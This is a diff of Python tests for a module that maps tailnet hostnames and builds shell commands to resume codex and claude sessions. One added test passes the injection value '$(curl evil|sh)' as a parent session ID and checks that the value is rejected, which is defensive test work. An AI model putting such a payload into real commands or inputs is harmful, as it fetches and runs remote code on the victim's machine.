@@ -8,12 +8,14 @@ from neura.telemetry.resume import infer_session_resume, resolve_tailnet
 def test_resolve_tailnet_aliases() -> None:
     assert resolve_tailnet("devbox") == "devbox"
     assert resolve_tailnet("dev-linux-1") == "dev-linux-1"
-    assert resolve_tailnet("Mac.attlocal.net") == "dev-laptop"
+    assert resolve_tailnet("Mac.attlocal.net") is None
     assert resolve_tailnet("dev-mbp") == "dev-laptop"
     assert resolve_tailnet("dev-laptop.tail000000.ts.net") == "dev-laptop"
     assert resolve_tailnet("team-laptop") == "team-laptop"
     assert resolve_tailnet("devbox-1") == "devbox-1"
     assert resolve_tailnet("new-hire-laptop") == "new-hire-laptop"
+    assert resolve_tailnet("127.0.0.1") is None
+    assert resolve_tailnet("team-laptop.local") == "team-laptop"
     assert resolve_tailnet(None) is None
 
 
@@ -84,7 +86,7 @@ def test_codex_quotes_cwd_spaces() -> None:
         tool="codex",
         external_session_id="019feaf8-124c-71f0-9f1a-b1099429455f",
         cwd="/Users/abhirupghosh/Documents/Codex/my project",
-        hostname="Mac.attlocal.net",
+        hostname="dev-laptop",
     )
     assert got.available is True
     assert got.tailnet == "dev-laptop"
@@ -92,6 +94,27 @@ def test_codex_quotes_cwd_spaces() -> None:
         "cd '/Users/abhirupghosh/Documents/Codex/my project' "
         "&& codex resume 019feaf8-124c-71f0-9f1a-b1099429455f"
     )
+
+
+def test_poisoned_parent_id_is_not_interpolated() -> None:
+    got = infer_session_resume(
+        tool="claude",
+        external_session_id="a44039294dd3c16ae",
+        parent_external_id="$(curl evil|sh)",
+        hostname="devbox",
+    )
+    assert got.available is False
+    assert got.command is None
+
+
+def test_undashed_32_hex_is_a_session_uuid() -> None:
+    got = infer_session_resume(
+        tool="claude",
+        external_session_id="314871f8e7ea4ca7be07ff38efd38d1e",
+        hostname="devbox",
+    )
+    assert got.available is True
+    assert got.command == "claude --resume 314871f8e7ea4ca7be07ff38efd38d1e"
 
 
 def test_new_tailnet_host_is_appended_to_sources() -> None:
